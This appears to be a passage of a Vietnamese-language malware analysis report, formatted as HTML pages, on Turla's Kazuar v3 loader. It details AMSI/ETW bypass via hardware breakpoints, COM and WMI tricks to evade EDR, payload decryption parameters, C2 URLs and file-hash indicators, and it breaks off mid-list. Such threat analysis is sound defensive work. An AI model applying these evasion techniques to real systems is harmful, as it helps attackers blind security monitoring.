+        <li><strong>Bước nhảy cuối cùng:</strong> Trong cả hai trường hợp, trình xử lý kết thúc bằng cách điều chỉnh con trỏ lệnh <strong>Instruction Pointer (<code>RIP</code>)</strong> về địa chỉ trả về của hàm gọi. Thao tác này giúp luồng thực thi "nhảy qua" hoàn toàn logic bảo mật, khiến hệ thống tin rằng các hàm đã chạy xong và xác nhận mọi thứ đều an toàn.</li>
+      </ul>
+    </li>
+  </ol>
+
+  <p>Thay vì chỉnh sửa mã trên đĩa hay vá byte trong bộ nhớ, cách triển khai này thực hiện một thao tác chuyển ngữ cảnh (<em>context switch</em>) để đánh lừa chính bộ xử lý tự giám sát luồng chạy của mình. Điểm then chốt nhất của đoạn mã này là đảm bảo cơ chế bypass có hiệu lực ngay lập tức: trong khi các hàm tiêu chuẩn như <code>SetThreadContext</code> có thể không phát huy tác dụng tức thời hoặc thiếu ổn định, mẫu mã độc sử dụng hàm Native API <code>NtContinue</code>. Hàm này nhận cấu trúc <code>CONTEXT</code> đã chỉnh sửa và buộc CPU lập tức hủy bỏ trạng thái hiện tại để áp dụng trạng thái mới. Ngay khoảnh khắc <code>NtContinue</code> được gọi, các thanh ghi phần cứng của CPU được cập nhật để chặn bắt các hàm mục tiêu ngay khi chúng được gọi. Khi CPU chạm địa chỉ đích, ngoại lệ phần cứng phát sinh sẽ bị trình xử lý tùy chỉnh bắt lấy, giả mạo kết quả "sạch" và bỏ qua hoàn toàn hàm bảo mật.</p>
+
+  <div class="callout is-tip">
+    <p><strong>Mã PoC tham khảo:</strong> Tác giả đã công bố bản PoC cho kỹ thuật bypass ETW và AMSI này tại: <a href="https://github.com/TheEnergyStory/PatchlessEtwAndAmsiBypass" target="_blank" rel="noopener">https://github.com/TheEnergyStory/PatchlessEtwAndAmsiBypass</a></p>
+  </div>
+
+  <p>Tiếp theo là chi tiết cách mã độc tận dụng COM để tạo dữ liệu Registry, đồng thời khởi tạo và đăng ký nhiều ứng dụng có thể gọi qua COM nhằm thực thi các payload Kazuar.</p>
+
+  <h4>Nhân bản đăng ký COM <code>ADODB.Stream</code> qua WMI</h4>
+
+  <p>Đầu tiên, mã độc sao chép thông tin đăng ký của đối tượng COM <code>ADODB.Stream</code> từ nhánh <code>HKEY_CLASSES_ROOT</code> (nhánh Registry cấp toàn máy) sang nhánh <code>HKEY_CURRENT_USER</code> (<code>HKCU</code>) để phục vụ các thao tác tệp ẩn danh, cụ thể là tạo tệp COM-visible .NET assembly. Thông thường, đăng ký của <code>ADODB.Stream</code> chỉ nằm trong <code>HKEY_CLASSES_ROOT</code> và không tồn tại mặc định trong <code>HKCU</code>. Bằng cách nhân bản đăng ký COM này, mã độc lợi dụng thứ tự tìm kiếm COM của Windows — vốn mặc định ưu tiên các mục cấp người dùng (<code>HKCU</code>) trước cấp hệ thống (<code>HKLM</code>). Thủ thuật này chủ yếu là một kỹ thuật né tránh (<em>evasion</em>) nhằm qua mặt các công cụ <strong>Endpoint Detection and Response (EDR)</strong> và hệ thống giám sát hành vi thường chỉ tập trung kiểm tra các vị trí cấp toàn máy tiêu chuẩn đối với những lớp COM nhạy cảm.</p>
+
+  <div class="diagram-box">
+    <div class="diagram-title">Sơ đồ 3: Nhân bản đăng ký COM ADODB.Stream qua WMI</div>
+    <div class="diagram-flow">
+      <div class="diag-node stage-1">
+        <div class="diag-node-hdr"><span><code>hpbprndiLOC.dll</code> — Khởi tạo phiên WMI 64-bit</span><span class="diag-pill">CLSID_WbemLocator</span></div>
+        Gắn <code>CLSID_WbemContext</code> với <code>__ProviderArchitecture = 64</code> và <code>__RequiredArchitecture = 64</code> để vượt qua WOW64 Registry Redirector.
+      </div>
+      <div class="diag-arrow">↓ Giao tiếp WMI qua lớp <code>StdRegProv</code></div>
+      <div class="diag-node stage-2">
+        <div class="diag-node-hdr"><span><code>wmiprvse.exe</code> — Thực thi thay mặt mã độc</span><span class="diag-pill">Trusted System Host</span></div>
+        Đọc thông tin đăng ký <code>ADODB.Stream</code> từ <code>HKEY_CLASSES_ROOT</code> (64-bit native view) và ghi bản sao vào <code>HKCU\Software\Classes</code> nhằm tránh để tiến trình mã độc tự ghi Registry trực tiếp.
+      </div>
+    </div>
+  </div>
+
+  <p>Để sao chép dữ liệu đăng ký, mã độc khởi tạo một phiên 64-bit chuyên biệt bằng cách tạo thực thể của đối tượng <code>CLSID_WbemLocator</code> và tận dụng <strong>Windows Management Instrumentation (WMI)</strong> thông qua lớp <code>StdRegProv</code>. Để đảm bảo tương tác với Registry 64-bit gốc thay vì chế độ ảo hóa <strong>WOW64 (Windows-on-Windows 64-bit)</strong>, mã độc sử dụng đối tượng <code>CLSID_WbemContext</code> và gán cụ thể hai cờ <code>__ProviderArchitecture</code> cùng <code>__RequiredArchitecture</code> bằng <code>64</code>, buộc dịch vụ WMI không dùng <strong>Registry Redirector</strong>. Nhờ đẩy thao tác nhân bản Registry sang dịch vụ WMI, các hành động đọc và ghi thực tế không xuất phát từ chính tiến trình mã độc mà được thực thi bởi tiến trình hệ thống hợp lệ <code>wmiprvse.exe</code>.</p>
+
+  <h4>Tạo thư mục qua COM Shell Automation (<code>explorer.exe</code>)</h4>
+
+  <p>Để tạo thư mục đích chứa tệp COM-visible .NET assembly, mã độc dùng <strong>COM Shell Automation</strong> nhằm tương tác với giao diện Windows. Thủ thuật tạo thư mục thông qua chính shell của hệ điều hành khiến hành vi trông ít đáng ngờ hơn nhiều.</p>
+
+  <div class="diagram-box">
+    <div class="diagram-title">Sơ đồ 4: Tạo thư mục qua COM Shell Automation (explorer.exe)</div>
+    <div class="diagram-flow">
+      <div class="diag-node stage-1">
+        <div class="diag-node-hdr"><span><code>hpbprndiLOC.dll</code> → <code>CoCreateInstance(CLSID_ShellWindows)</code></span><span class="diag-pill">Item(0)</span></div>
+        Gắn vào một cửa sổ <code>explorer.exe</code> đang mở, duyệt phân cấp đối tượng: <code>Document</code> → <code>Application</code> → đối tượng <code>Shell</code> cấp cao nhất.
+      </div>
+      <div class="diag-arrow">↓ RPC tới <code>explorer.exe</code></div>
+      <div class="diag-node stage-2">
+        <div class="diag-node-hdr"><span><code>NameSpace("C:")</code> → <code>NewFolder(...)</code></span><span class="diag-pill">explorer.exe</span></div>
+        Tạo chuỗi thư mục <code>C:\ProgramData\WindowsSupport\Packages\Drivers</code> dưới danh nghĩa tiến trình hệ thống <code>explorer.exe</code>.
+      </div>
+    </div>
+  </div>
+
+  <p>Mã độc trước tiên khởi tạo lớp <code>CLSID_ShellWindows</code> để truy cập tập hợp các cửa sổ File Explorer đang mở. Bằng cách gọi phương thức <code>Item(0)</code>, nó gắn vào một cửa sổ <code>explorer.exe</code> đang hoạt động, sau đó duyệt qua hệ thống phân cấp đối tượng của shell từ thuộc tính <code>Document</code> tới <code>Application</code> cho đến khi chạm đối tượng <code>Shell</code> cấp cao nhất. Từ đây, nó gọi <code>NameSpace</code> trỏ tới <code>C:\</code> và thực thi <code>NewFolder</code> để tạo chuỗi thư mục <code>ProgramData\WindowsSupport\Packages\Drivers</code>. Do yêu cầu được xử lý qua <strong>Remote Procedure Calls (RPC)</strong>, hành động tạo thư mục không bị quy cho tiến trình mã độc mà hiển thị như xuất phát từ <code>explorer.exe</code>, giúp vượt qua các công cụ bảo mật chỉ theo dõi những chương trình khả nghi trực tiếp tạo thư mục.</p>
+
+  <div class="callout is-tip">
+    <p><strong>Mã PoC tham khảo:</strong> Tác giả đã tạo bản PoC cho kỹ thuật tạo thư mục này tại: <a href="https://github.com/TheEnergyStory/ShellWindowComFolderCreate" target="_blank" rel="noopener">https://github.com/TheEnergyStory/ShellWindowComFolderCreate</a></p>
+  </div>
+
+  <h4>Ghi tệp .NET Assembly ra đĩa qua <code>ADODB.Stream</code></h4>
+
+  <p>Tiếp theo, mã độc giải mã COM-visible .NET assembly vào bộ nhớ và dùng đối tượng COM <code>ADODB.Stream</code> (vừa nhân bản) để ghi tệp xuống đĩa:</p>
+
+  <div class="diagram-box">
+    <div class="diagram-title">Sơ đồ 5: Ghi tệp .NET Assembly ra đĩa qua ADODB.Stream</div>
+    <div class="diag-grid-3">
+      <div class="diag-node stage-1">
+        <div class="diag-node-hdr"><span>1. Cấu hình Stream</span></div>
+        <code>Type = 1</code> (nhị phân)<br><code>Mode = 3</code> (đọc/ghi)
+      </div>
+      <div class="diag-node stage-2">
+        <div class="diag-node-hdr"><span>2. Nạp bộ đệm</span></div>
+        <code>Open()</code> khởi tạo memory stream → <code>Write(decrypted_bytes)</code>
+      </div>
+      <div class="diag-node stage-warn">
+        <div class="diag-node-hdr"><span>3. Lưu &amp; Đóng</span></div>
+        <code>SaveToFile("...\jtjdypzmb.yqg")</code> → <code>Close()</code> (không gọi trực tiếp Win32 file API)
+      </div>
+    </div>
+  </div>
+
+  <p>Trước tiên nó cấu hình môi trường cho stream bằng cách đặt thuộc tính <code>Type</code> thành <code>1</code> (chế độ nhị phân) để xử lý byte thô và thuộc tính <code>Mode</code> thành <code>3</code> (quyền đọc/ghi) để thao tác bộ đệm. Sau khi cấu hình xong, mã độc gọi phương thức <code>Open</code> để khởi tạo luồng bộ nhớ nội bộ, truyền các byte của COM-visible .NET assembly đã giải mã vào stream qua phương thức <code>Write</code>, rồi gọi <code>SaveToFile</code> để ghi payload từ bộ nhớ xuống thư mục đích. Cuối cùng, nó gọi <code>Close</code> để xả bộ đệm và chấm dứt phiên làm việc, để lại tệp tại <code>C:\ProgramData\WindowsSupport\Packages\Drivers\jtjdypzmb.yqg</code> mà không cần gọi trực tiếp các API hệ thống tệp tiêu chuẩn.</p>
+
+  <h4>Đăng ký 3 đối tượng COM &amp; Thực thi qua COM Surrogate (<code>dllhost.exe</code>)</h4>
+
+  <p>Tận dụng đối tượng <code>CLSID_WbemLocator</code> đã khởi tạo trước đó, mã độc tạo ba mục đăng ký đối tượng COM riêng biệt trong Registry làm điểm nhập cho COM-visible .NET assembly <code>jtjdypzmb.yqg</code>.</p>
+
+  <p>Mã độc đăng ký ba đối tượng COM này trong khóa <code>HKEY_CURRENT_USER\Software\Classes\CLSID</code> nhằm đảm bảo persistence ở cấp người dùng. Nếu tiến trình hiện tại đang chạy với đặc quyền quản trị (<em>administrative privileges</em>), nó cũng tạo các mục tương tự trong <code>HKEY_LOCAL_MACHINE\Software\Classes\CLSID</code> để tác động trên toàn hệ thống. Việc tự tạo thủ công các khóa này tái lập chính xác quy trình đăng ký mà công cụ hợp lệ <code>Regasm.exe</code> thường thực hiện khi công khai một .NET assembly cho các COM client.</p>
+
+  <div class="diagram-box">
+    <div class="diagram-title">Sơ đồ 6: Đăng ký COM trong Registry &amp; Thực thi qua COM Surrogate (dllhost.exe)</div>
+    <div class="diag-grid-2">
+      <div class="diag-node stage-2">
+        <div class="diag-node-hdr"><span>Cấu trúc Khóa <code>{CLSID}</code> (HKCU / HKLM)</span><span class="diag-pill">Regasm Equivalent</span></div>
+        <ul class="diag-kv-list">
+          <li>Thành phần <code>IbadessasGrvionana</code> gắn <code>AppId</code> duy nhất &amp; <code>ProgId</code></li>
+          <li><code>InprocServer32\(Default)</code> = <code>mscoree.dll</code></li>
+          <li><code>Assembly</code> &amp; <code>Class</code> = định danh managed</li>
+          <li><code>CodeBase</code> = <code>file:///C:\ProgramData\...\jtjdypzmb.yqg</code></li>
+          <li><code>RuntimeVersion</code> = <code>v4.0.30319</code> (.NET 4.0+)</li>
+          <li><code>ThreadingModel</code> = <code>Both</code> (tối ưu apartment)</li>
+        </ul>
+      </div>
+      <div class="diag-node stage-3">
+        <div class="diag-node-hdr"><span>Kích hoạt 3 COM Surrogate</span><span class="diag-pill">svchost.exe → dllhost.exe</span></div>
+        <ul class="diag-kv-list">
+          <li><code>hpbprndiLOC.dll</code> gọi <code>CoCreateInstance</code> cho 3 <code>{CLSID}</code></li>
+          <li>Truyền mảng byte payload mã hóa + seed <code>2337973361</code> vào <code>EeseOleAscaUtcent</code></li>
+          <li>Windows sinh 3 tiến trình <code>dllhost.exe</code> con dưới <code>svchost.exe</code></li>
+          <li>Mỗi <code>dllhost.exe</code> nạp <code>mscoree.dll</code> → <code>jtjdypzmb.yqg</code> → chạy riêng biệt <code>KERNEL</code>, <code>WORKER</code>, <code>BRIDGE</code></li>
+        </ul>
+      </div>
+    </div>
+  </div>
+
+  <p>Mỗi khóa <code>{CLSID}</code> định danh thành phần là <code>IbadessasGrvionana</code> và liên kết nó với một <code>AppId</code> duy nhất, trong khi <code>ProgId</code> cung cấp tên định danh thân thiện cho cùng lớp đó. Trọng tâm của cơ chế thực thi nằm ở khóa con <code>InprocServer32</code>, nơi chỉ định <code>mscoree.dll</code> (.NET runtime engine) làm trình xử lý chính. Các cấu hình khác bên trong khóa này gồm chuỗi <code>Assembly</code> và <code>Class</code> xác định danh tính managed, cùng mục <code>CodeBase</code> trỏ thẳng tới payload tại <code>file:///C:\ProgramData\WindowsSupport\Packages\Drivers\jtjdypzmb.yqg</code>. Việc khóa <code>RuntimeVersion</code> về <code>v4.0.30319</code> buộc hệ thống nạp đích danh CLR của .NET Framework 4.0 (và mới hơn), đảm bảo assembly được tải chính xác bất kể các phiên bản .NET cũ hơn có trên máy. Đặt <code>ThreadingModel</code> là <code>Both</code> giúp đối tượng chạy mượt trong mọi loại <em>apartment</em> mà không bị suy giảm hiệu năng do <em>marshaling</em>.</p>
+
+  <p>Cuối cùng, mã độc khởi tạo từng đối tượng trong ba đối tượng COM vừa đăng ký để nạp và thực thi lần lượt từng payload Kazuar v3 (<code>KERNEL</code>, <code>WORKER</code>, <code>BRIDGE</code>) trực tiếp từ bộ nhớ. Để khởi chạy, loader truyền mảng byte payload Kazuar đã mã hóa cùng chuỗi hạt giống mật mã (<em>cryptographic seed</em>) <code>2337973361</code> vào phương thức công khai <code>EeseOleAscaUtcent</code> của COM-visible .NET assembly. Khi một thực thể được kích hoạt, .NET runtime phân tích tệp <code>jtjdypzmb.yqg</code> và bắc cầu giao tiếp COM thông qua Interop, cho phép chạy bên trong tiến trình <code>dllhost.exe</code> (COM surrogate) nằm dưới <code>svchost.exe</code> để cô lập. Kiến trúc này đảm bảo mọi hoạt động độc hại về sau của Kazuar đều được quy cho tiến trình surrogate thay vì <code>hpbprndi.exe</code>.</p>
+
+  <div class="page-footer">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Trang 3</span>
+  </div>
+</section>
+
+<!-- ==================== TRANG 4 ==================== -->
+<section id="pdf-page-4" class="pdf-page print-break-after" data-page="4">
+  <div class="running-header">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Giai đoạn 2 &amp; 3 · Kết luận</span>
+  </div>
+
+  <h2>Giai đoạn 2: COM-visible .NET Assembly</h2>
+
+  <p>Tệp COM-visible .NET assembly <code>jtjdypzmb.yqg</code> là một DLL đóng vai trò cầu nối giữa native loader và các payload .NET của Kazuar. Tệp này cũng bị obfuscate nặng với tên namespace, class, method, biến... được tạo ngẫu nhiên kèm mã rác trộn lẫn với mã thực.</p>
+
+  <p>Khi native loader kích hoạt COM đối với <code>jtjdypzmb.yqg</code> bằng lệnh gọi <code>CoCreateInstance</code>, Windows tra cứu Registry để tìm thông tin đăng ký của thành phần. Đối với một .NET assembly, khóa <code>InprocServer32</code> trỏ tới <code>mscoree.dll</code> thay vì chính tệp DLL — cơ chế chuyển hướng này giúp hệ điều hành bàn giao quyền điều khiển sang môi trường managed. Vì thông tin đăng ký của <code>jtjdypzmb.yqg</code> có <code>AppID</code> trỏ tới một GUID, DLL được cấu hình để chạy qua surrogate: Windows khởi chạy <code>dllhost.exe</code> (COM surrogate) làm tiến trình chủ (<em>host process</em>); nếu không có cấu hình này, <code>mscoree.dll</code> sẽ bị nạp thẳng vào không gian bộ nhớ của tiến trình gọi. Khi hoạt động, <code>mscoree.dll</code> khởi tạo <strong>Common Language Runtime (CLR)</strong> và nạp .NET assembly vào một <code>AppDomain</code>.</p>
+
+  <p>Để lấp khoảng cách kiến trúc giữa mã native unmanaged và mã .NET managed, CLR tạo ra một <strong>COM Callable Wrapper (CCW)</strong>. CCW này là một bộ proxy trong bộ nhớ cung cấp bảng hàm ảo (<em>vtable</em>) tiêu chuẩn cho tiến trình native gọi tới, khiến đối tượng .NET trông giống hệt một thành phần COM truyền thống. Khi native loader gọi phương thức <code>EeseOleAscaUtcent</code>, nó đi theo con trỏ trong vtable của CCW tới một stub bên trong CLR, kích hoạt quá trình <em>marshaling</em> để chuyển đổi kiểu dữ liệu unmanaged thành đối tượng .NET managed. Cuối cùng, CLR nhảy vào ngữ cảnh thực thi managed của tệp .NET DLL.</p>
+
+  <p>Khi quyền thực thi được chuyển sang .NET assembly, phương thức công khai <code>EeseOleAscaUtcent</code> được gọi. Phương thức này nằm trong lớp công khai <code>IbadessasGrvionana</code> thuộc global namespace, được định nghĩa như sau:</p>
+
+  <pre class="code-dark"><code>[<span class="tok-type">Guid</span>(<span class="tok-str">&quot;13F2FC89-E0C6-40EB-9A8D-945471F6E010&quot;</span>)]
+[<span class="tok-type">ComVisible</span>(<span class="tok-kw">true</span>)]
+[<span class="tok-type">ClassInterface</span>(<span class="tok-type">ClassInterfaceType</span>.None)]
+<span class="tok-kw">public</span> <span class="tok-kw">class</span> <span class="tok-fn">IbadessasGrvionana</span>
+{
+    ...
+}</code></pre>
+
+  <p>Trước tiên, một <code>GUID</code> được gán làm địa chỉ định danh duy nhất (CLSID) cho lớp. Thuộc tính <code>ComVisibleAttribute</code> đặt bằng <code>true</code> giúp phơi bày lớp managed <code>IbadessasGrvionana</code> ra thế giới COM unmanaged. Đặt <code>ClassInterfaceType</code> bằng <code>None</code> đảm bảo không có class interface tự động nào được sinh ra, nghĩa là lớp chỉ cho phép truy cập gắn kết muộn (<em>late-bound access</em>) qua interface <code>IDispatch</code> hoặc thông qua các interface mà lớp triển khai tường minh.</p>
+
+  <p>Phương thức công khai <code>EeseOleAscaUtcent</code> có chữ ký như sau:</p>
+
+  <pre class="code-dark"><code><span class="tok-kw">public</span> <span class="tok-kw">void</span> <span class="tok-fn">EeseOleAscaUtcent</span>(<span class="tok-type">string</span> DomonokDindesi, <span class="tok-type">byte</span>[] TacGesynfiGesex, <span class="tok-type">string</span> LomsLutDetsRstws, <span class="tok-type">bool</span> RerenconGewoge, <span class="tok-type">bool</span> IlutsChpeAutypetm, <span class="tok-type">bool</span> StrkGechconDrm)
+{
+    ...
+}</code></pre>
+
+  <p>Tham số <code>DomonokDindesi</code> thiết lập ngữ cảnh bằng cách chỉ định đường dẫn thư mục của module trên hệ thống. Payload Kazuar assembly đã mã hóa được truyền qua mảng byte <code>TacGesynfiGesex</code> và giữ nguyên trạng thái bất hoạt cho đến khi được xử lý cùng hạt giống mật mã <code>LomsLutDetsRstws</code>. Để đảm bảo payload chỉ thực thi trong đúng môi trường mục tiêu, phương thức hỗ trợ ba cờ boolean (<code>RerenconGewoge</code>, <code>IlutsChpeAutypetm</code>, <code>StrkGechconDrm</code>) nhằm thêm muối (<em>salt</em>) động vào khóa giải mã bằng tên người dùng cục bộ, tên miền và tên máy tính tương ứng. Quá trình thêm muối hoạt động bằng cách truy xuất có điều kiện các chuỗi môi trường này qua các hàm phụ trợ rồi ghép nối vào đầu khóa gốc theo đúng thứ tự: <strong>tên miền → tên máy tính → tên người dùng → chuỗi khóa gốc <code>LomsLutDetsRstws</code></strong>. Cách tiếp cận nhiều lớp này (<em>environmental keying</em>) giúp đảm bảo rằng nếu dữ liệu mã hóa bị mang đi phân tích trong sandbox hoặc trên một máy trạm khác, sai lệch khóa sẽ ngăn chặn việc giải mã và nạp phản chiếu (<em>reflective loading</em>) assembly Kazuar. Dù cơ chế khóa theo môi trường này đã được tích hợp sẵn, nó lại không được kích hoạt trong mẫu phân tích này.</p>
+
+  <p>COM-visible .NET assembly cũng triển khai lại chính kỹ thuật bypass AMSI và ETW của native loader dưới dạng các <strong>C# function delegate</strong>. Sử dụng <code>GetModuleHandle</code> và <code>GetProcAddress</code>, mã nguồn xác định địa chỉ bộ nhớ của các hàm native như <code>AmsiScanBuffer</code> và <code>NtTraceControl</code>, sau đó dùng <code>GetDelegateForFunctionPointer</code> ánh xạ các địa chỉ này thành managed delegate để môi trường C# có thể gọi mã unmanaged và thao tác vùng nhớ bảo mật tại thời điểm chạy (<em>runtime</em>). Logic thực thi cũng gọi <code>GetThreadContext</code>, <code>AddVectoredExceptionHandler</code> và <code>NtContinue</code> để kiểm soát luồng thực thi mức thấp; nó đăng ký trình xử lý ngoại lệ tùy chỉnh qua <code>AddVectoredExceptionHandler</code> và dùng các phương thức của <code>System.Runtime.InteropServices.Marshal</code> để thao tác trực tiếp cấu trúc bộ nhớ native và trạng thái luồng.</p>
+
+  <p>Cuối cùng, assembly giải mã và giải nén payload bằng thuật toán <strong>Rijndael (AES)</strong> ở chế độ <strong>CBC</strong> với chuẩn đệm <strong>ISO10126</strong>. Vật liệu mật mã được dẫn xuất từ chuỗi hạt giống <code>2337973361</code> qua hai thuật toán băm khác nhau: mã băm <strong>MD5</strong> của chuỗi dùng làm vector khởi tạo (<strong>IV</strong>), còn mã băm <strong>SHA-256</strong> của cùng chuỗi đó đóng vai trò khóa giải mã. Sau khi giải mã, nó tiến hành giải nén <strong>RAW inflate</strong> rồi thực thi payload.</p>
+
+  <h2>Giai đoạn 3: Các Payload Kazuar</h2>
+
+  <p>Cả ba payload Kazuar v3 (<code>KERNEL</code>, <code>WORKER</code>, <code>BRIDGE</code>) đều là các tệp thực thi <code>.NET EXE assembly</code> bị obfuscate bằng cùng thuật toán áp dụng cho COM-visible .NET assembly. Với thiết kế dạng module (<em>modular design</em>), Kazuar tách chuỗi thực thi thành ba thành phần chuyên biệt cùng chia sẻ nền tảng vận hành chung:</p>
+
+  <ul>
+    <li><strong><code>KERNEL</code>:</strong> Chứa logic cốt lõi và đóng vai trò bộ điều phối chính, chịu trách nhiệm xử lý tác vụ (<em>task processing</em>), ghi phím (<em>keylogging</em>), quản lý dữ liệu cấu hình và nhiều chức năng khác. Module này được cấu hình sử dụng thư mục <code>C:\ProgramData\WindowsGraphicalDevice</code> để lưu dữ liệu và mang nhãn agent <code>AGN-RR-01</code>.</li>
+    <li><strong><code>WORKER</code>:</strong> Đảm nhiệm giám sát vận hành bằng cách theo dõi môi trường và trạng thái bảo mật của máy nạn nhân cùng nhiều nhiệm vụ khác. Nhật ký thực thi cho thấy nó chủ động theo dõi các sản phẩm phòng thủ gồm <strong>Kaspersky Endpoint Security</strong>, <strong>Symantec</strong>, <strong>Dr.Web</strong> và <strong>Windows Defender</strong>.</li>
+    <li><strong><code>BRIDGE</code>:</strong> Đóng vai trò lớp giao tiếp mạng, thực hiện truyền tải và đánh cắp dữ liệu (<em>exfiltration</em>) từ thư mục dữ liệu cục bộ thông qua một loạt đường dẫn plugin WordPress bị xâm nhập:
+      <ul class="ioc-list">
+        <li><code>https://download.originalapk[.]com/wp-content/plugins/loginizer/styles/</code></li>
+        <li><code>https://portal.northernfruit[.]com/wp-content/plugins/file-away/core/</code></li>
+        <li><code>https://arianeconseil[.]online/wp-includes/sitemaps/html/</code></li>
+      </ul>
+    </li>
+  </ul>
+
+  <p>Kiến trúc ba tầng này giúp mã độc duy trì tính mô-đun hóa cao đồng thời giữ dấu vết (<em>footprint</em>) gọn nhẹ. Phân tích chi tiết logic bên trong từng module nằm ngoài phạm vi bài viết này; Palo Alto Networks đã có một bài phân tích rất chi tiết về Kazuar mà phần lớn thông tin nhiều khả năng vẫn còn giá trị tham khảo.</p>
+
+  <h2>Kết luận</h2>
+
+  <p>Kazuar v3 loader của Turla là một chuỗi lây nhiễm đa giai đoạn tinh vi được thiết kế chuyên biệt để vượt qua các lớp bảo mật hiện đại. Chuỗi bắt đầu từ một tệp VBScript sơ khai đóng vai trò điểm nhập, chịu trách nhiệm thả (<em>drop</em>) và kích hoạt native loader cùng các payload Kazuar. Thành phần native thực hiện các quy trình bypass bảo mật — bao gồm làm mù cơ chế giám sát cục bộ — trước khi sử dụng kỹ thuật điều hướng luồng điều khiển phức tạp để bàn giao thực thi cho một COM-visible .NET assembly. Đặc điểm nhận diện nổi bật của mối đe dọa này là việc phụ thuộc nặng nề vào COM và kỹ thuật sideloading qua MFC satellite DLL.</p>
+
+  <p>Bằng cách nhúng logic thực thi vào hệ thống con COM của Windows, mã độc đạt độ ẩn mình cao khi ngụy trang hành vi thành các tương tác hợp lệ giữa những tiến trình hệ thống đáng tin cậy. Tích hợp COM này mở đường cho giai đoạn cuối: giải mã và nạp trực tiếp trong bộ nhớ ba payload Kazuar v3 (<code>KERNEL</code>, <code>WORKER</code>, <code>BRIDGE</code>). Kiến trúc mô-đun, các kỹ thuật bypass cùng sự phụ thuộc vào COM giúp chiến dịch tấn công duy trì độ bền bỉ, tính tàng hình và khả năng né tránh phát hiện cao.</p>
+
+  <h2>Tệp mẫu (Files)</h2>
+
+  <p>Toàn bộ các tệp độc hại kèm trình cài đặt driver máy in hợp lệ có chữ ký số của Hewlett-Packard có thể tải về tại tệp lưu trữ trên trang gốc (mật khẩu: <code>"kazuar_infected"</code>): <code>turla_kazuar_v3_loader.zip</code>.</p>
+
+  <div class="page-footer">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Trang 4</span>
+  </div>
+</section>
+
+<!-- ==================== TRANG 5 ==================== -->
+<section id="pdf-page-5" class="pdf-page print-break-after" data-page="5">
+  <div class="running-header">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Chỉ dấu Xâm nhập (IOC) &amp; Luật YARA</span>
+  </div>
+
+  <h2>Chỉ dấu Xâm nhập (Indicators of Compromise — IOC)</h2>
+
+  <h3>Mã băm tệp (SHA-256)</h3>
+
+  <div class="table-wrapper">
+    <table>
+      <thead>
+        <tr>
+          <th>SHA-256</th>
+          <th class="ws-nowrap">Tên tệp (trên đĩa)</th>
+          <th class="ws-nowrap">Tên tệp (nội bộ)</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td class="hash-cell">3db10e71dab8710fb69b5c65c48382f43be3e4c79456d7a7abd5a7059873f581</td>
+          <td class="ws-nowrap"><code>8RWRLT.vbs</code></td>
+          <td class="ws-nowrap"><code>-</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">69908f05b436bd97baae56296bf9b9e734486516f9bb9938c2b8752e152315d4</td>
+          <td class="ws-nowrap"><code>hpbprndiLOC.dll</code></td>
+          <td class="ws-nowrap"><code>Hsauxvhwcpicf.dll</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">866824f2474ad603576b12b83831b2acc12d378f0ef4d0b20df10639b04c44da</td>
+          <td class="ws-nowrap"><code>jtjdypzmb.yqg</code></td>
+          <td class="ws-nowrap"><code>IbadessasGrvionana.exe</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">befa1695fcee9142738ad34cb0bfb453906a7ed52a73e2d665cf378775433aa8</td>
+          <td class="ws-nowrap"><code>jayb.dadk</code></td>
+          <td class="ws-nowrap"><code>-</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">c1f278f88275e07cc03bd390fe1cbeedd55933110c6fd16de4187f4c4aaf42b9</td>
+          <td class="ws-nowrap"><code>-</code> (KERNEL Kazuar v3)</td>
+          <td class="ws-nowrap"><code>TyntGextctidv.exe</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">458ca514e058fccc55ee3142687146101e723450ebd66575c990ca55f323c769</td>
+          <td class="ws-nowrap"><code>kgjlj.sil</code></td>
+          <td class="ws-nowrap"><code>-</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">436cfce71290c2fc2f2c362541db68ced6847c66a73b55487e5e5c73b0636c85</td>
+          <td class="ws-nowrap"><code>-</code> (WORKER Kazuar v3)</td>
+          <td class="ws-nowrap"><code>SthtbMexprVacu.exe</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">b755e4369f1ac733da8f3e236c746eda94751082a3031e591b6643a596a86acb</td>
+          <td class="ws-nowrap"><code>pkrfsu.ldy</code></td>
+          <td class="ws-nowrap"><code>-</code></td>
+        </tr>
+        <tr>
+          <td class="hash-cell">6eb31006ca318a21eb619d008226f08e287f753aec9042269203290462eaa00d</td>
+          <td class="ws-nowrap"><code>-</code> (BRIDGE Kazuar v3)</td>
+          <td class="ws-nowrap"><code>CokeCefshsVeit.exe</code></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h3>Địa chỉ mạng &amp; Hạ tầng C2</h3>
+
+  <ul class="ioc-list">
+    <li><strong>Địa chỉ IP:</strong> <code>185.126.255[.]132</code></li>
+    <li><strong>Tên miền DNS:</strong> <code>esetcloud[.]com</code></li>
+    <li><strong>C2 URLs:</strong>
+      <ul>
+        <li><code>https://download.originalapk[.]com/wp-content/plugins/loginizer/styles/</code></li>
+        <li><code>https://portal.northernfruit[.]com/wp-content/plugins/file-away/core/</code></li>
+        <li><code>https://arianeconseil[.]online/wp-includes/sitemaps/html/</code></li>
+      </ul>
+    </li>
+  </ul>
+
+  <h3>Thư mục, Tệp &amp; Registry trên Windows</h3>
+
+  <ul class="ioc-list">
+    <li><strong>Thư mục Windows:</strong>
+      <ul>
+        <li><code>%LOCALAPPDATA%\Programs\HP\Printer\Drive</code> <em>(ghi chú: trong bài gốc mục IOC ghi <code>Drive</code>, trong script VBScript là <code>Driver</code>)</em></li>
+        <li><code>C:\ProgramData\WindowsSupport\Packages\Drivers</code></li>
+        <li><code>C:\ProgramData\WindowsGraphicalDevice</code></li>
+      </ul>
+    </li>
+    <li><strong>Tệp Windows:</strong>
+      <ul>
+        <li><code>%LOCALAPPDATA%\Temp\dksuluc.hpn</code></li>
